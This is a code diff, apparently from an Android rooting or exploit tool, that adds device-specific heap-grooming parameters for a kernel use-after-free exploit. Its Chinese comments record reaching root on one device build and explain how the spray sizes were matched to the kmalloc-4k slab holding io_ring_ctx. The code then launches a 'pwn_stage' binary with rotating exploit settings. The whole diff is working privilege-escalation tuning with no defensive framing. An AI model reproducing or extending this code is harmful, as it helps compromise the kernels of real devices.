@@ -1962,6 +1962,20 @@ done
             return "env REBIRTH_SCAN=1 REBIRTH_TIMING=1 " +
                 "KP_BEHIND_SIZE=$bsz REBIRTH_PREFILL_PLAIN=$p REBIRTH_GROOM_WAIT_MS=$g "
         }
+        // X60 GT 10.0.0.175 (gfb0096ef85d2)：12-30 16:26 实测沿用 g240cf 首轮
+        // behind=512 (skb data ~1216) 23s 内 ooo1=91、1 次 rmem=0 root=1，UAF 已打穿，
+        // 但 Stage A 二次采样读回全 0x4242...（'B' 哨兵抢占 UAF 槽，slide_ok=0），
+        // 说明该 5.10.236 构建的 io_ring_ctx 与 'B' 哨兵同落在 kmalloc-4k。
+        // 首轮换 behind=2048 (skb data ~2752, kmalloc-4k) 与 ring 对齐，并保留
+        // 高门限相位的 prefill=2560/groom=40；后续重试仍覆盖 1024/512 等 kmalloc-2k 档。
+        val agi175Kernel = deviceInfo().kernel.contains("gfb0096ef85d2")
+        fun agi175ScanEnv(phase: Int): String {
+            val bsz = intArrayOf(2048, 1536, 2560, 1024, 512, 3072)[phase % 6]
+            val p = intArrayOf(2560, 2560, 2304, 2816, 2560, 2176)[phase % 6]
+            val g = intArrayOf(40, 40, 25, 60, 45, 30)[phase % 6]
+            return "env REBIRTH_SCAN=1 REBIRTH_TIMING=1 " +
+                "KP_BEHIND_SIZE=$bsz REBIRTH_PREFILL_PLAIN=$p REBIRTH_GROOM_WAIT_MS=$g "
+        }
         fun startStage(env: String) {
             // 【坑】环境变量必须经 env 传给 setsid 启动的程序。直接写 `setsid REBIRTH_SCAN=1 ./pwn_stage`
             // 会让 setsid 把 "REBIRTH_SCAN=1" 当作可执行文件名，报 No such file 后什么都没跑。
@@ -2113,6 +2127,7 @@ done
                         startStage(
                             when {
                                 slowSoc -> slowScanEnv(quarantineRetries)
+                                agi175Kernel -> agi175ScanEnv(quarantineRetries)
                                 agi240Kernel -> agi240ScanEnv(quarantineRetries)
                                 is515Default -> phase515Env(quarantineRetries)
                                 else -> env
@@ -2233,6 +2248,11 @@ done
             slowSoc -> runStage(
                 slowScanEnv(0),
                 "启动 pwn_stage（三簇平台全量扫描 + prefill=2560/groom=40ms + 相位轮换）…",
+                exploitTimeoutMs, 25_000L, fatalOnMiss = true, stageBBudgetMs = 240_000L
+            )
+            agi175Kernel -> runStage(
+                agi175ScanEnv(0),
+                "启动 pwn_stage（X60 GT 10.0.0.175 全量扫描 + behind=2048 相位）…",
                 exploitTimeoutMs, 25_000L, fatalOnMiss = true, stageBBudgetMs = 240_000L
             )
             agi240Kernel -> runStage(
